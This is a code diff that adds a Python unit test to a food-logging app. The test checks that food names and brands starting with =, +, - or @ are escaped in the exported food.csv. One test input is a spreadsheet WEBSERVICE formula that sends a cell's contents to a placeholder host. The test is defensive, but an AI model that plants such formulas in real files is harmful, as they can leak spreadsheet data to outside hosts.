@@ -389,6 +389,27 @@ def testTheReadableHistoryHasEveryEntryAndEveryDay(clock):
         "2026-10-26,training,340,4,19.5,36.3,3200,160,90,440,250"]
 
 
+def testAFoodNameCantRunAsAFormulaInFoodCsv():
+    """SR1.5: anyone can edit Open Food Facts, so a name or brand starting with = + - or @ gets a ' in front in the
+    readable food.csv, and stays as it is everywhere else."""
+    import csv
+    import io
+
+    from ambrosia.rules.foods import LoggedFood, Values
+    from ambrosia.rules.history import readableFiles
+
+    def row(name, brand):
+        logged = LoggedFood("l1", monday, "lunch", dt.datetime(2026, 10, 26, 12, tzinfo=dt.UTC), "f1", name,
+                            Values(100, 10, 5, 2), 100.0, brand)
+        files = readableFiles([logged], {}, lambda date: "training", lambda date, kind: None, monday)
+        return list(csv.reader(io.StringIO(files["food.csv"])))[1][2:4]
+
+    assert row('=WEBSERVICE("https://x.example/"&A1)', "@Brand") == ["'=WEBSERVICE(\"https://x.example/\"&A1)",
+                                                                    "'@Brand"]
+    assert row("+1", "-Brand") == ["'+1", "'-Brand"]
+    assert row("Rahka 0%", "Ingman") == ["Rahka 0%", "Ingman"]
+
+
 # --- The protein shake (AM12.3) -------------------------------------------------------------------
 
 def shakeLogs(app):
